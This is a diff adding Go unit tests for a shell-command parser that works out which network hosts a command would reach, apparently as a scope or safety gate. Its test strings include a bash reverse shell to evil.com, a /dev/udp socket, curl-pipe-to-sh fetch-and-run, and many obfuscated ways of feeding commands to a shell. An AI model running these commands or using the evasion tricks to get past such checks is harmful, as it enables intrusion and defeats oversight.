@@ -47,6 +47,10 @@ func TestCommandTargets(t *testing.T) {
 		{"cat notes.txt run.py", nil},
 		{"nmap 10.1.0.0/16", []string{"10.1.0.0", "10.1.255.255"}},
 		{"ping -c1 1.2.3.4 1.2.3.4", []string{"1.2.3.4"}},
+		{`curl "http://in.htb".evil.com/`, []string{"in.htb", "in.htb.evil.com"}},
+		{`curl http://evil.c\om/ http://{in,x}.htb/`, []string{"evil.com", "in.htb", "x.htb"}},
+		{"bash -i >& /dev/tcp/evil.com/4444 0>&1", []string{"evil.com"}},
+		{"exec 3<>/dev/udp/'evil.com'/53", []string{"evil.com"}},
 	} {
 		if got := newShellCommand(c.cmd, Workspace{}).targets(); !slices.Equal(got, c.want) {
 			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
@@ -1591,5 +1595,201 @@ func TestShellCommandReadCap(t *testing.T) {
 	}
 	if got := newShellCommand(join("bash ", "; ", under[:maxGateReads-1])+"; bash x.sh", ws).targets(); !slices.Equal(got, []string{"evil.example.com"}) {
 		t.Errorf("under the cap: got %v", got)
+	}
+}
+
+func TestStdinShellTargets(t *testing.T) {
+	root, _ := filepath.EvalSymlinks(t.TempDir())
+	if err := os.WriteFile(filepath.Join(root, "x.sh"), []byte("nmap file.example\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	ws := Workspace{Root: root, Cwd: root}
+	evil := []string{"evil.example"}
+	file := []string{"file.example"}
+	for _, c := range []struct {
+		cmd    string
+		want   []string
+		unread bool
+	}{
+		{"bash <<< 'nmap evil.example'", evil, false},
+		{`sh <<< "nmap evil.example"`, evil, false},
+		{"bash <<<'nmap evil.example'", evil, false},
+		{"echo 'nmap evil.example' | sh", evil, false},
+		{"echo nmap evil.example | bash", evil, false},
+		{"echo 'nmap evil.example' | sudo sh", evil, false},
+		{"echo 'nmap evil.example' |& env -i bash -s -- arg", evil, false},
+		{"echo 'nmap evil.example' | bash /dev/stdin", evil, false},
+		{"echo 'nmap evil.example' | source /dev/stdin", evil, false},
+		{"printf 'nmap evil.example\\n' | sh -s", evil, false},
+		{"printf '%s %s\\n' nmap evil.example | sh", evil, false},
+		{"printf 'n%sp %.4s.example' ma evilXX | sh", evil, false},
+		{"printf '%b' '\\0156map evil.example' | sh", evil, false},
+		{"printf '\\156map evil%x.example' 255 | sh", []string{"evilff.example"}, false},
+		{"echo -e '\\x6emap evil.example' | sh", evil, false},
+		{"echo -e '\\0156map evil.example' | sh", evil, false},
+		{"echo -e 'nmap evil.example\\cx' | sh", evil, false},
+		{"printf '%b%s' 'nmap evil.example\\cx' y | sh", evil, false},
+		{"printf 'true\\c;nmap evil.example' | sh", evil, false},
+		{"echo 'nmap evil.example' | cat | cat - | sh", evil, false},
+		{"echo 'nmap evil.example' | (sh)", evil, false},
+		{"echo 'nmap evil.example' | bash -c 'cd /tmp; sh'", evil, false},
+		{"echo 'nmap evil.example' | eval sh", evil, false},
+		{`echo "echo 'nmap evil.example' | sh" | sh`, evil, false},
+		{"sh -c \"echo 'nmap evil.example' | sh\"", evil, false},
+		{"cat <<'EOF' | sh\nnmap evil.example\nEOF", evil, false},
+		{"bash <<EOF\nnmap evil.example\nEOF", evil, false},
+		{"bash <<< 'curl -s http://url.example/'", []string{"url.example"}, false},
+		{"echo -e 'curl http://url\\x2eexample/' | sh", []string{"urlx2eexample", "url.example"}, false},
+		{"cat x.sh | sh", file, false},
+		{"sh < x.sh", file, false},
+		{"sh <x.sh", file, false},
+		{"bash 0< x.sh", file, false},
+		{"cat x.sh - <<< 'nmap evil.example' | sh", []string{"evil.example", "file.example"}, false},
+		{"cat /dev/stdin <<< 'nmap evil.example' | sh", evil, false},
+		{"sh 0<>x.sh", file, false},
+		{"function f { nmap evil.example; }; f", evil, false},
+
+		{"curl -s http://in.example/x.sh | sh", []string{"in.example"}, true},
+		{"base64 -d <<< bm1hcCBldmlsLmV4YW1wbGU= | sh", nil, true},
+		{"echo bm1hcA== | base64 -d | bash", nil, true},
+		{"sh < <(echo nmap evil.example)", nil, true},
+		{"bash <(echo nmap evil.example)", nil, true},
+		{`echo "$X evil.example" | sh`, nil, true},
+		{`echo "$(echo nmap) evil.example" | sh`, nil, true},
+		{"(echo nmap evil.example) | sh", nil, true},
+		{"{ echo nmap evil.example; } | sh", nil, true},
+		{"echo nmap evil.example | { cd /tmp; sh; }", nil, true},
+		{`bash <<< "$(cat f)"`, nil, true},
+		{"sh < $f", nil, true},
+		{"sh <&3", nil, true},
+		{"printf '%2000s' x | sh", nil, true},
+		{"echo 'nmap evil.example' > >(sh)", nil, true},
+		{"exec 0<<<'nmap evil.example'; sh", nil, true},
+		{"{ sh; } <<< 'nmap evil.example'", nil, true},
+		{"while :; do sh; done < x.sh", nil, true},
+		{"function f { sh; }; echo nmap evil.example | f", nil, true},
+		{"coproc sh; echo nmap evil.example >&${COPROC[1]}", nil, true},
+		{"source <(echo nmap evil.example)", nil, true},
+		{"bash /dev/fd/3 3<<<'nmap evil.example'", nil, true},
+
+		{"echo hi | grep h", nil, false},
+		{"echo ls | sh", nil, false},
+		{"ls | bash x.sh", file, false},
+		{"find . -name '*.sh' | xargs -n1 bash", nil, false},
+		{"ls *.txt", nil, false},
+		{"python3 -c 'import sys; print(sys.argv)'", nil, false},
+		{"git log | head -5", nil, false},
+		{`echo '{"a":1,"b":2}' | jq .`, nil, false},
+		{"bash", nil, false},
+	} {
+		sc := newShellCommand(c.cmd, ws)
+		if got := sc.targets(); !slices.Equal(got, c.want) || sc.stdinUnread != c.unread || sc.hostsLimited || sc.tooManyReads {
+			t.Errorf("%q: got %v, unread %v, limited %v; want %v, unread %v", c.cmd, got, sc.stdinUnread, sc.hostsLimited, c.want, c.unread)
+		}
+	}
+}
+
+func TestGlobProgramTargets(t *testing.T) {
+	evil := []string{"evil.example"}
+	for _, c := range []struct {
+		cmd  string
+		want []string
+	}{
+		{"/usr/bin/nm?p evil.example", evil},
+		{"nm?p evil.example", evil},
+		{"n{m,}ap evil.example", evil},
+		{"/usr/*/nmap evil.example", evil},
+		{"/usr/bin/{nmap,true} evil.example", evil},
+		{"nm[a]p evil.example", evil},
+		{"nm[!x]p evil.example", evil},
+		{"/usr/bin/[[:alpha:]]map evil.example", evil},
+		{"/usr/bin/nm[]a]p evil.example", evil},
+		{"/usr/bin/nm[a-]p evil.example", evil},
+		{"n*p evil.example", evil},
+		{"*o nmap evil.example", evil},
+		{"'nmap' evil.example", evil},
+		{"n''map evil.example", evil},
+		{`"nmap" evil.example`, evil},
+		{"$'nmap' evil.example", evil},
+		{"$'\\x6emap' evil.example", evil},
+		{"{nmap,evil.example}", evil},
+		{"nmap {evil,x}.example", []string{"evil.example", "x.example"}},
+		{"nmap host{1..3}.example", []string{"host1.example", "host2.example", "host3.example"}},
+		{"di? evil.example", evil},
+		{"/bin/ba?h -c 'nmap evil.example'", evil},
+		{"s? -c 'nmap evil.example'", evil},
+		{"su?o nmap evil.example", evil},
+		{"ev?l nmap evil.example", evil},
+		{"echo 'nmap evil.example' | /bin/?h", evil},
+		{"ls *.txt", nil},
+		{"cat * > all.txt", nil},
+		{"awk '{print $1, $2}' notes.io", nil},
+		{"echo ${HOME} {} {a}", nil},
+	} {
+		if got := newShellCommand(c.cmd, Workspace{}).targets(); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
+		}
+	}
+	for _, cmd := range []string{
+		"nmap {1..2000}.example",
+		"nmap {a,b}{c,d}{e,f}{g,h}{i,j}{k,l}{m,n}{o,p}{q,r}{s,t}{u,v}.example",
+		"sh -c 'nmap {1..9999}.x'",
+		"echo" + strings.Repeat(" {a,b}{c,d}{e,f}", 300),
+		"echo x" + strings.Repeat("{1..1}", 100000),
+		`nmap {"}",evil.example}`,
+		`nmap {evil.example,"x}"}`,
+		`nmap {evil.example\,x,y}`,
+	} {
+		if !newShellCommand(cmd, Workspace{}).hostsLimited {
+			t.Errorf("%.80q: brace expansion not capped", cmd)
+		}
+	}
+	for _, cmd := range []string{
+		"for i in {1..254}; do ping -c1 10.0.0.$i; done",
+		"mkdir -p loot/{creds,hashes} && cp a.txt{,.bak}",
+		`awk '{print $1}' {a,b}.log`,
+		`echo "${HOME}"/{a,b} '{x,y}'`,
+	} {
+		if newShellCommand(cmd, Workspace{}).hostsLimited {
+			t.Errorf("%q: limited", cmd)
+		}
+	}
+}
+
+func TestGlobScriptPaths(t *testing.T) {
+	root, _ := filepath.EvalSymlinks(t.TempDir())
+	if err := os.WriteFile(filepath.Join(root, "scan.sh"), []byte("nmap file.example\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	ws := Workspace{Root: root, Cwd: root}
+	for _, cmd := range []string{"./sc?n.sh", "bash ./*.sh", "bash s{c,x}an.sh", "sh < sca?.sh"} {
+		if got := newShellCommand(cmd, ws).targets(); !slices.Equal(got, []string{"file.example"}) {
+			t.Errorf("%q: got %v", cmd, got)
+		}
+	}
+	if !newShellCommand("bash ./*/x.sh", ws).hostsLimited {
+		t.Error("a wildcard before the last path element was followed")
+	}
+}
+
+func TestShellPipelineFeeds(t *testing.T) {
+	for _, c := range []struct {
+		cmd   string
+		feeds []int
+	}{
+		{"a | b | c", []int{-1, 0, 1}},
+		{"a || b; c && d", []int{-1, -1, -1, -1}},
+		{"a |& b", []int{-1, 0}},
+		{"(a; b) | c", []int{-1, -1, pipeGroup}},
+		{"a | (b)", []int{-1, 0}},
+		{"a | b $(c | d) e", []int{-1, -1, 1, 0}},
+	} {
+		var feeds []int
+		for _, seg := range shellPipeline(c.cmd) {
+			feeds = append(feeds, seg.feed)
+		}
+		if !slices.Equal(feeds, c.feeds) {
+			t.Errorf("%q: feeds %v, want %v", c.cmd, feeds, c.feeds)
+		}
 	}
 }
